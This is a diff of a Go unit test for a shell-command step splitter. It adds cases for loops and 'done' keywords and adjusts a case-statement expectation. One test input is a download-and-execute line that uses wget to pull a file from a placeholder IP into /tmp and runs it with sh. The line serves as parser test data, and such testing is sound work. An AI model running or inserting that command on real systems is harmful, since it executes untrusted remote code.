@@ -60,14 +60,16 @@ func TestLabActs(t *testing.T) {
 func TestLabSteps(t *testing.T) {
 	for cmd, want := range map[string][]string{
 		"cd /tmp; wget http://198.51.100.7/a && sh a": {"cd /tmp", "wget http://198.51.100.7/a", "sh a"},
-		`echo "a;b"; id`:                  {`echo "a;b"`, "id"},
-		`echo 'a&&b' || id`:               {`echo 'a&&b'`, "id"},
-		`echo a\;b; id`:                   {`echo a\;b`, "id"},
-		"nohup x >/dev/null 2>&1 &":       {"nohup x >/dev/null 2>&1 &"},
-		"case $A in x) a;; y) b;; esac":   {"case $A in x) a", "y) b", "esac"},
-		"a\nb\r\n\nc":                     {"a", "b", "c"},
-		`sh -c 'cd /tmp; ./a' >/dev/null`: {"cd /tmp", "./a"},
-		`it's broken; still one`:          {`it's broken; still one`},
+		`echo "a;b"; id`:                       {`echo "a;b"`, "id"},
+		`echo 'a&&b' || id`:                    {`echo 'a&&b'`, "id"},
+		`echo a\;b; id`:                        {`echo a\;b`, "id"},
+		"nohup x >/dev/null 2>&1 &":            {"nohup x >/dev/null 2>&1 &"},
+		"case $A in x) a;; y) b;; esac":        {"case $A in x) a", "y) b; esac"},
+		"for B in x y; do ./$B; done; rm -f x": {"for B in x y", "do ./$B; done", "rm -f x"},
+		"done; id":                             {"done", "id"},
+		"a\nb\r\n\nc":                          {"a", "b", "c"},
+		`sh -c 'cd /tmp; ./a' >/dev/null`:      {"cd /tmp", "./a"},
+		`it's broken; still one`:               {`it's broken; still one`},
 	} {
 		if got := labSteps(cmd); strings.Join(got, "¦") != strings.Join(want, "¦") {
 			t.Errorf("%q: %q", cmd, got)
